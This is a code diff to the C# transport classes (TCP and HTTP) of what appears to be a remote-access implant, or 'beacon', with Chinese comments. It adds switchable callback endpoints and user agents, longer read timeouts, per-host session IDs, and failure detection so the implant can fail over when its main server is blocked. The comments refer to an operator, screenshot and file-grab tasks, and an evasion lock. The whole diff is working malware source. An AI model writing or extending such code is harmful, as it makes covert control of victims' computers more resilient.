@@ -23,10 +23,30 @@ namespace Yj
         public byte[] BuildId;
         public byte[] Psk;
         public string SessionId = "";
+        // F2：由 Agent 按当前端点注入；参数less 构造保持旧行为（读 Cfg）。
+        public string Host = Cfg.Host;
+        public int Port = Cfg.Port;
+        public string Kind = Cfg.Transport_;
+        public string UriPollPath = Cfg.UriPoll;
+        public string AgentString = Cfg.UserAgent;
+        public string EndpointMode = Cfg.Mode;
+        public bool LastOk = true;
 
         public abstract void Connect();
         public abstract List<Dictionary<string, object>> Roundtrip(byte[] payload);
         public virtual void Close() { }
+
+        protected void ApplyEndpoint(Endpoint ep)
+        {
+            if (ep == null) return;
+            Host = ep.Host;
+            Port = ep.Port;
+            Kind = ep.Transport;
+            UriPollPath = ep.UriPoll;
+            AgentString = ep.UserAgent;
+            EndpointMode = ep.Mode;
+            Name = ep.Transport;
+        }
 
         protected void Init()
         {
@@ -87,13 +107,27 @@ namespace Yj
         public TcpClient Client;
         public NetworkStream Stream;
         readonly object _sendLock = new object();
+        int _readTimeoutSeconds = 0;
 
         public TcpTransport() { Name = "tcp"; Init(); }
+        public TcpTransport(Endpoint ep) : this() { ApplyEndpoint(ep); }
+
+        public void SetReadTimeoutSeconds(int seconds)
+        {
+            if (seconds < 60) seconds = 60;
+            if (seconds > 259200) seconds = 259200;
+            _readTimeoutSeconds = seconds;
+            try
+            {
+                if (Stream != null) Stream.ReadTimeout = seconds * 1000;
+            }
+            catch (Exception) { }
+        }
 
         public override void Connect()
         {
             Client = new TcpClient();
-            Client.Connect(Cfg.Host, Cfg.Port);
+            Client.Connect(Host, Port);
             Stream = Client.GetStream();
             // 内核 keepalive：空闲 30 秒开始探测、每 5 秒一次、3 次无响应报错。
             //
@@ -123,7 +157,9 @@ namespace Yj
             // idle 永远是小的，表现是「睡醒之后永不上线」。
             // 有限超时到点抛 IOException，读线程退出、主循环重连。
             // 取值按心跳周期放大，正常空闲连接不会被误杀。
-            int readTo = Math.Max(180, Math.Min(900, Cfg.Sleep * 3 + 60));
+            int readTo = _readTimeoutSeconds > 0
+                ? _readTimeoutSeconds
+                : Math.Max(180, Math.Min(900, Cfg.Sleep * 3 + 60));
             Stream.ReadTimeout = readTo * 1000;
             Stream.WriteTimeout = 30000;
             byte[] serverPub = Convert.FromBase64String(Cfg.ServerPubB64);
@@ -245,11 +281,12 @@ namespace Yj
         string _base;
 
         public HttpTransport() { Name = "http"; Init(); }
+        public HttpTransport(Endpoint ep) : this() { ApplyEndpoint(ep); }
 
         public override void Connect()
         {
-            _scheme = Cfg.Transport_ == "https" ? "https" : "http";
-            _base = _scheme + "://" + Cfg.Host + ":" + Cfg.Port;
+            _scheme = Kind == "https" ? "https" : "http";
+            _base = _scheme + "://" + Host + ":" + Port;
             byte[] serverPub = Convert.FromBase64String(Cfg.ServerPubB64);
             Channel = DoHandshakeClient(serverPub, delegate (byte[] hello)
             {
@@ -258,7 +295,9 @@ namespace Yj
                 if (st != 200) throw new ProtocolException("握手 HTTP " + st);
                 return ack;
             });
-            SessionId = Proto.SessionIdFor(BuildId);
+            // v3 握手带 host_uid，HTTP 轮询头的 sid 必须同源（sid3），
+            // 否则同一 NAT 后多台主机会被服务端当成同一个会话互相顶掉。
+            SessionId = Proto.SessionIdForHost(BuildId, Util.HostUid());
         }
 
         int Post(string path, byte[] body, string sessionHeader, out byte[] resp)
@@ -273,7 +312,7 @@ namespace Yj
                 var req = (HttpWebRequest)WebRequest.Create(_base + path);
                 req.Method = "POST";
                 req.ContentType = "application/octet-stream";
-                req.UserAgent = Cfg.UserAgent;
+                req.UserAgent = AgentString;
                 // 超时按载荷大小分档。小包短超时，避免心跳被拖住。
                 //
                 // HTTP 轨的 download / grab / screenshot 都走这条通道：
@@ -333,14 +372,24 @@ namespace Yj
             // 非 200、返回空表，操作员看到「执行 mask 后会话掉线」。
             // 用 TryEnter 带超时：拿不到就本轮不发、返回空表，进下一轮。
             byte[] blob = null;
+            LastOk = true;
             if (!Monitor.TryEnter(EvasionDeep.Xz, 5000))
+            {
+                LastOk = false;
                 return new List<Dictionary<string, object>>();
+            }
             try { blob = Channel.Seal(payload); }
             finally { Monitor.Exit(EvasionDeep.Xz); }
 
             byte[] data;
-            int st = Post(Cfg.UriPoll, blob, SessionId, out data);
-            if (st != 200) return new List<Dictionary<string, object>>();
+            int st = Post(UriPollPath, blob, SessionId, out data);
+            if (st != 200)
+            {
+                // F2：不能把非 200 静默当成「本轮没有任务的空列表」，
+                // 否则主端点被墙后 beacon 永远以为自己还活着。
+                LastOk = false;
+                throw new ProtocolException("poll HTTP " + st);
+            }
             List<Dictionary<string, object>> outp;
             if (!Monitor.TryEnter(EvasionDeep.Xz, 5000))
                 return new List<Dictionary<string, object>>();
